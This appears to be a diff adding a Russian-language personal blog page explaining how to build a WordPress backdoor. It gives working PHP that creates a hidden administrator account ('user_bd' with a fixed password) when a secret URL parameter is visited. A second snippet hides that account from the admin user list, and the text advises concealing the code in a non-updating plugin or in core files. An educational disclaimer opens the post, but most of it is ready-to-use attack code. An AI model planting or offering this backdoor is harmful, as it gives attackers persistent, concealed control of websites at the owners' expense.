@@ -1,0 +1,86 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Как сделать backdoor в WordPress — alexandr.pw</title>
+<link rel="stylesheet" href="../css/style.css">
+</head>
+<body data-base="../">
+<header class="head">
+  <a class="logo" href="../index.html">alexandr.pw</a>
+  <nav class="nav">
+    <a href="../index.html#work" data-i18n="nav.work"></a>
+    <a href="../index.html#articles" data-i18n="nav.articles"></a>
+    <a href="../index.html#clients" data-i18n="nav.clients"></a>
+    <a href="../index.html#contact" data-i18n="nav.contact"></a>
+  </nav>
+  <div class="lang" id="lang"></div>
+</header>
+<main>
+  <article class="post">
+    <p class="muted"><time>2021-11-22</time> · <span data-i18n="post.ru"></span></p>
+    <h1>Как сделать backdoor в WordPress</h1>
+    <div class="body">
+<p class="wp-block-paragraph">Данный материал размещен в образовательных целях и не призывает читателя создавать backdoor на сайтах.</p>
+
+
+
+<p class="wp-block-paragraph">На самом деле данный бэкдор довольно простой и его задача создавать пользователя на программном уровне при переходе на определенный URL сайта. Таким образом даже если дальнейший пользователь сайта удалить нашего пользователя, то мы всегда сможем создать нового точного такого-же.</p>
+
+
+
+<!--more-->
+
+
+
+<p class="wp-block-paragraph">И так, приступим к созданию нашего пользователя:</p>
+
+
+
+<pre class="wp-block-code"><code lang="php" class="language-php">add_action( 'wp_head', 'w45345p_custom_func_bd' );
+function w45345p_custom_func_bd() {
+	if ( md5( $_GET['backdoor'] ) == '34d1f91fb2e514b8576fab1a75a89a6b' ) {
+		require( 'wp-includes/registration.php' );
+		if ( !username_exists( 'admin_dev' ) ) {
+			$user_id = wp_create_user( 'user_bd', 'password_bd' );
+			$user = new WP_User( $user_id );
+			$user->set_role( 'administrator' );
+		}
+	}
+}</code></pre>
+
+
+
+<p class="wp-block-paragraph">Данным кодом мы создаем пользователя <code>user_bd</code> с паролем <code>password_bd</code> .</p>
+
+
+
+<p class="wp-block-paragraph">Чтоб данный код заработал, он размещается в файле шаблона functions.php, но я бы стал размещать его допустим в каком-то не обновляемом плагине, либо отключил бы функцию обновления CMS и куда-то в ядро посадил бы такой код. После того как бы разместили данный код, заходим на сайт и в конце URL вставляем <code>/?backdoor=go</code> , таким образом мы создаем нашего пользователя. Это еще не все, наш пользователь будет виден в админке, что вызовет подозрение, надо его скрыть. Что бы это сделать, нам понадобится следующий код:</p>
+
+
+
+<pre class="wp-block-code"><code lang="php" class="language-php">function w45345p_hide_specific_user($user_search) {
+	global $wpdb;
+	$user_search->query_where = str_replace('WHERE 1=1',
+	"WHERE 1=1 AND {$wpdb->users}.user_login != 'user_bd'",
+	$user_search->query_where
+	);
+}
+add_action('pre_user_query','w45345p_hide_specific_user');</code></pre>
+
+
+
+<p class="wp-block-paragraph">Таким образом мы скрываем пользователя user_bd, но можем и своего пользователя скрыть если надо.</p>
+
+
+
+<p class="wp-block-paragraph">После всех манипуляций, наша запасная дверь на сайте готова.</p>
+</div>
+    <p><a class="btn" href="../index.html#articles" data-i18n="post.back"></a></p>
+  </article>
+</main>
+<footer class="foot"><span>© <span id="year"></span> alexandr.pw</span></footer>
+<script src="../js/app.js"></script>
+</body>
+</html>
